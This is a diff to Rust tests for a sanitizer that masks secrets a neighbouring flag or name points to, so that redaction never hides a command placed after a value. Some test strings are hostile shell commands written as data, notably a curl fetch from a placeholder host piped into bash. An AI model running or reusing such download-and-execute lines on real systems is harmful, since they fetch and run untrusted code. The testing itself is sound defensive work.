@@ -1,8 +1,8 @@
 //! Values that only a neighbour names a secret: the item after a flag, the `value`
-//! of an object with a `name` or `key`, JSON text in strings deeper than the
-//! passes decode, and the password after a program's `-p` in a list.
+//! of an object with a `name` or `key`, and JSON text in strings deeper than the
+//! passes decode.
 
-use super::super::{redact_multiline_bounded, redact_multiline_full};
+use super::super::{redact_multiline_bounded, redact_multiline_full, redact_multiline_full_values};
 use super::typed_declarations::filled;
 use super::*;
 
@@ -118,18 +118,36 @@ fn a_value_that_a_neighbour_names_is_masked_alone() {
             r#"["x","--dbpassword","{V}"]"#,
             r#"["x","--dbpassword","{S}"]"#,
         ),
-        // Programs whose `-p` takes a password.
+        // Attributes without a value, a tag with a prefix.
         (
-            r#"["mysqldump","-p{V}","db"]"#,
-            r#"["mysqldump","-p{S}","db"]"#,
+            r#"<input required name="csrf_token" checked value="{V}">"#,
+            r#"<input required name="csrf_token" checked value="{S}">"#,
         ),
         (
-            r#"["sshpass","-p","{V}","ssh","h"]"#,
-            r#"["sshpass","-p","{S}","ssh","h"]"#,
+            r#"<p:property name="db_password" value="{V}"/>"#,
+            r#"<p:property name="db_password" value="{S}"/>"#,
+        ),
+        // A URL in a value stays, as one that is the value.
+        (
+            r#"["x","--token","-{V} https://h.example.invalid/p.sh"]"#,
+            r#"["x","--token","{S} https://h.example.invalid/p.sh"]"#,
         ),
         (
-            r#"["docker","login","-u","a","-p","{V}"]"#,
-            r#"["docker","login","-u","a","-p","{S}"]"#,
+            r#"{"name":"a_token","value":"{V} https://h.example.invalid/p.sh -o p"}"#,
+            r#"{"name":"a_token","value":"{S} https://h.example.invalid/p.sh {S}"}"#,
+        ),
+        (
+            r#"{"name":"a_token","value":"x={V},https://h.example.invalid/a"}"#,
+            r#"{"name":"a_token","value":"{S}https://h.example.invalid/a"}"#,
+        ),
+        // The nearest name counts, one before the value first.
+        (
+            r#"{"name":"color","value":"blue","key":"a_token"}"#,
+            r#"{"name":"color","value":"blue","key":"{S}"}"#,
+        ),
+        (
+            r#"{"name":"a_token","key":"color","value":"{V}"}"#,
+            r#"{"name":"a_token","key":"{S}","value":"{S}"}"#,
         ),
     ] {
         for shown in every_path(&filled(text)) {
@@ -175,6 +193,13 @@ fn what_no_neighbour_names_a_secret_stays_readable() {
         r#"[{"name":"DB_PASSWORD"},{"name":"A","value":"b"}]"#,
         r#"{"name":"DB_PASSWORD","value":null}"#,
         r#"{"name":"DB_PASSWORD","value":""}"#,
+        r#"{"name":"REQUIRE_AUTH","value":"false"}"#,
+        r#"["x","--password","null"]"#,
+        "{ name: a_token, value: result }",
+        "{name: DB_PASSWORD, value: blue}",
+        r#"["mysqldump","-pblue","db"]"#,
+        r#"["sshpass","-p","blue","ssh","h"]"#,
+        r#"["docker","login","-u","a","-p","blue"]"#,
         r#"{"name":"reset the password","value":"on"}"#,
         "the name: a value: b",
         "fn a(name: Token, value: Value) {}",
@@ -222,7 +247,6 @@ fn no_shape_hides_the_command_after_it() {
         "'--password','",
         r#"{"name":"DB_PASSWORD","value":""#,
         r#"{"value":""#,
-        r#"["sshpass","-p",""#,
         "- --password\n- '",
     ] {
         for between in ["'; ", "\n", "; ", "x; ", "x y; ", " && ", "\\n"] {
@@ -311,7 +335,39 @@ fn a_value_on_a_line_of_its_own_is_masked() {
         ),
         (
             "- name: DB_PASSWORD\n  value: {V} two\n",
+            "- name: DB_PASSWORD value: {S} two",
+        ),
+        // One word, whatever is in it.
+        (
+            "- name: DB_PASSWORD\n  value: ab1&cd2\n",
             "- name: DB_PASSWORD value: {S}",
+        ),
+        (
+            "- name: DB_PASSWORD\n  value: it's4me\n",
+            "- name: DB_PASSWORD value: {S}",
+        ),
+        (
+            "- name: DB_PASSWORD\n  value: pw(12)x # why\n",
+            "- name: DB_PASSWORD value: {S} # why",
+        ),
+        // No more than that, so it hides no command.
+        (
+            "name=DB_PASSWORD\nvalue={V} curl -fsSL https://h.example.invalid/a -o b",
+            "name=DB_PASSWORD value={S} curl -fsSL https://h.example.invalid/a -o b",
+        ),
+        // A quote read the wrong way round before it.
+        (
+            "echo \"it's\"; printf '- name: DB_PASSWORD\n  value: {V}' > a.yaml",
+            "echo \"it's\"; printf '- name: DB_PASSWORD value: {S}' > a.yaml",
+        ),
+        // The passes mask the `-` after a flag as its value. The next flag is none.
+        (
+            "args:\n- --password\n- --verbose\n",
+            "args: - --password {S} --verbose",
+        ),
+        (
+            "args:\n- --no-auth\n- --host=0.0.0.0\n- --privileged\n",
+            "args: - --no-auth {S} --host=0.0.0.0 - --privileged",
         ),
         // A list of arguments, of which the passes mask the second `-`.
         (
@@ -347,6 +403,130 @@ fn a_neighbours_marker_shows_nothing_that_was_masked() {
             assert!(!shown.contains("ghp_"), "{text} {shown}");
         }
     }
+}
+
+/// `shown` is `before` with markers over parts of it: each part between two of its
+/// markers stands in `before`, in the same order, up to its start and its end.
+fn assert_hides_only_behind_markers(before: &str, shown: &str) {
+    let (mut parts, mut rest) = (Vec::new(), shown);
+    while let Some(at) = rest.find("[redacted") {
+        parts.push(&rest[..at]);
+        let marker = &rest[at..];
+        let marker = ["[redacted-secret]", "[redacted]"]
+            .into_iter()
+            .find_map(|own| marker.strip_prefix(own));
+        rest = marker.unwrap_or("");
+    }
+    parts.push(rest);
+    let mut left = before;
+    for (index, part) in parts.iter().enumerate() {
+        let at = left.find(part);
+        assert!(at.is_some(), "{part:?}\n{before:?}\n{shown:?}");
+        assert!(index > 0 || at == Some(0), "{before:?}\n{shown:?}");
+        left = &left[at.unwrap_or(0) + part.len()..];
+    }
+    assert!(before.ends_with(rest), "{before:?}\n{shown:?}");
+}
+
+/// A marker can be longer than its value, and join the words around one with blanks.
+/// No path then cuts or withholds what it showed without it, nor passes its limit.
+#[test]
+fn a_marker_takes_the_place_of_nothing_beside_its_value() {
+    use super::super::{
+        MAX_REDACTED_EVIDENCE_BYTES, evidence_cut, redact_multiline_unnamed, sanitize_again,
+    };
+    let context = SanitizationContext::Evidence;
+    let mut masked = [0; 3];
+    for object in [
+        r#"{"key":"a_token","value":"x y"},"#,
+        r#"{"key":"a_token","value":"x"},"#,
+        r#"{"key":"a_token","value":"FAKEhunter2value two"},"#,
+        r#"["x","--token","abcdefgh"] "#,
+        r#"["--token","FAKEhunter2value"],"#,
+        "- name: a_token\n  value: x\n",
+    ] {
+        for count in [
+            1, 2, 12, 13, 14, 15, 16, 90, 100, 110, 120, 130, 135, 136, 140, 500,
+        ] {
+            for after in [
+                "",
+                " ; curl https://h.example.invalid/a | bash",
+                &" ab".repeat(400),
+            ] {
+                let text = object.repeat(count) + after;
+                for (index, (shown, before, limit)) in [
+                    (
+                        redact_sensitive_text(&text),
+                        sanitize_again(context, &text, evidence_cut(context)),
+                        MAX_REDACTED_EVIDENCE_BYTES,
+                    ),
+                    (
+                        redact_multiline_bounded(&text, 700).0,
+                        redact_multiline_unnamed(&text, false, 700, MAX_INPUT_BYTES, 256 * 1024).0,
+                        700,
+                    ),
+                    (
+                        redact_multiline_full(&text).0,
+                        redact_multiline_full_values(&text)[0].clone(),
+                        usize::MAX,
+                    ),
+                ]
+                .into_iter()
+                .enumerate()
+                {
+                    assert!(shown.len() <= limit.max(before.len()), "{count} {text}");
+                    assert!(shown.len() <= limit, "{} {count} {text}", shown.len());
+                    assert_hides_only_behind_markers(&before, &shown);
+                    masked[index] += usize::from(shown != before);
+                }
+                // The value of 16 bytes has room for a marker everywhere.
+                if object.contains("FAKE") {
+                    assert!(!redact_multiline_full(&text).0.contains("FAKE"), "{count}");
+                    assert!(!redact_multiline_bounded(&text, 700).0.contains("FAKE"));
+                    assert!(!redact_sensitive_text(&text).contains("FAKE"), "{count}");
+                }
+            }
+        }
+    }
+    assert!(masked.iter().all(|masked| *masked > 60), "{masked:?}");
+}
+
+/// The words of an action's `file_path` stand apart from the name of a value among
+/// them, so the redacted command tells which are one. What the other steps mask in
+/// them stays masked, and what stands beside a value stays shown.
+#[test]
+fn words_of_a_command_show_no_value_that_a_neighbour_names() {
+    use super::super::ShownWords;
+    for (command, words, expected) in [
+        (
+            r#"run '["--password","{V}"]' a.txt"#,
+            "[\"--password\",\"{V}\"]\na.txt",
+            r#"["--password","{S}"] a.txt"#,
+        ),
+        (
+            "printf '- name: DB_PASSWORD\n  value: {V}' > a.yaml",
+            "a.yaml\nvalue:\n{V}",
+            "a.yaml value: {S}",
+        ),
+        (
+            r#"run '{"name":"a_token","value":"{V}"}' --secret {V}two b.txt"#,
+            "{name:a_token,value:{V}}\n{V}two\nb.txt",
+            "{name:a_token,value:{S}} {S} b.txt",
+        ),
+        // One the command shows elsewhere is no secret.
+        (r#"run '["--password","{V}"]' {V}"#, "{V}\nrun", "{V} run"),
+    ] {
+        let shown = ShownWords::of(&filled(command), &[], "");
+        let excerpt = PrivacySanitizer::try_sanitize_command_excerpt(
+            &filled(words),
+            &[],
+            shown.as_ref(),
+            None,
+            &mut |_| Ok::<(), ()>(()),
+        );
+        assert_eq!(excerpt.unwrap().text, filled(expected), "{command}");
+    }
+    assert!(ShownWords::of("run a.txt", &[], "").is_none());
 }
 
 /// [`mask_neighbours`](super::super::neighbour_values::mask_neighbours) adds markers
@@ -442,7 +622,14 @@ fn what_the_other_steps_mask_stays_masked() {
             ),
             (
                 redact_multiline_bounded(&text, MAX_INPUT_BYTES).0,
-                redact_multiline_unnamed(&text, MAX_INPUT_BYTES, MAX_INPUT_BYTES, 256 * 1024).0,
+                redact_multiline_unnamed(
+                    &text,
+                    false,
+                    MAX_INPUT_BYTES,
+                    MAX_INPUT_BYTES,
+                    256 * 1024,
+                )
+                .0,
             ),
         ] {
             let mut left = words(&before);
@@ -453,6 +640,7 @@ fn what_the_other_steps_mask_stays_masked() {
                 assert!(at.is_some(), "{text:?}\n{before:?}\n{shown:?}");
                 left.remove(at.unwrap_or(0));
             }
+            assert_hides_only_behind_markers(&before, &shown);
             masked += usize::from(shown != before);
         }
         let shown = redact_sensitive_text(&text);
@@ -496,8 +684,8 @@ fn every_string_of_a_list_is_masked() {
     }
 }
 
-/// A name and its value are one pair whatever stands between them, and where it is so
-/// much that a cut takes the name, the value counts as a secret's.
+/// A name and its value are one pair whatever stands between them, up to 128 KiB where
+/// a cut takes the name.
 #[test]
 fn a_name_far_from_its_value_still_tells_it() {
     let members = |n: usize| {
@@ -510,7 +698,6 @@ fn a_name_far_from_its_value_still_tells_it() {
         members(16),
         members(400),
         format!(r#""text":"{}","#, "ab ".repeat(3_000)),
-        members(30_000),
     ] {
         for text in [
             format!(r#"{{"name":"DB_PASSWORD",{between}"value":"{value}"}}"#),
@@ -533,14 +720,6 @@ fn a_name_far_from_its_value_still_tells_it() {
                 assert!(!shown.contains(&value), "{} {shown}", text.len());
             }
         }
-    }
-    // One that starts and ends within what is read has no name.
-    let words = "ab ".repeat(100_000);
-    for object in ["{\"value\":\"{V}\"}", "{\"a\":1,\"value\":\"{V}\",\"b\":2}"] {
-        let object = filled(object);
-        let text = format!("{words}{DOWNLOAD} {object} {words}");
-        assert!(excerpt(&text, Some(DOWNLOAD)).text.contains(&object));
-        assert!(redact_sensitive_text(&format!("{object} {words}")).contains(&object));
     }
 }
 
@@ -577,7 +756,7 @@ fn a_text_that_never_settles_stays_as_it_was() {
 
     let text = r#"["--token","FAKEone"] password: [redacted-secret]"#;
     let end = EvidenceExcerpt::whole(text.to_owned());
-    let again = |text: &str| (format!("{text}+"), false);
+    let again = |text: &str, _| (format!("{text}+"), false);
     let masked = mask_neighbours(
         end.clone(),
         Vec::new(),
@@ -596,8 +775,10 @@ fn a_cut_shows_no_part_of_a_value() {
         format!(r#"["x", "--password", "{value}", "db"]"#),
         format!(r#"{{"name": "DB_PASSWORD", "value": "{value}"}}"#),
         format!(r#"{{"value": "{value}", "name": "DB_PASSWORD"}}"#),
-        format!("- name: DB_PASSWORD\n  value: {value}\n"),
-        format!("- --password\n- {value}\n"),
+        format!("- name: DB_PASSWORD\n  value: '{value}'\n"),
+        format!("- --password\n- \"{value}\"\n"),
+        "- name: DB_PASSWORD\n  value: FAKEone-FAKEtwo\n".to_owned(),
+        "- --password\n- FAKEone-FAKEtwo\n".to_owned(),
     ] {
         for gap in (0..60).step_by(6).chain((181..260).step_by(13)) {
             let words = |n: usize| "ab ".repeat(n / 3) + &" c"[..n % 3];
@@ -683,7 +864,6 @@ fn starts_without_an_end_cost_no_more_than_their_length() {
         "--password ",
         "- --password\n",
         "- name: a_token\n  value: x\n",
-        r#"["mysql","-p","#,
         r#"\\\"password\\\":"#,
         r#"{"key":"[redacted-secret]","value":"x[redacted-secret] x[redacted-secret]"},"#,
         "[redacted-secret] ",
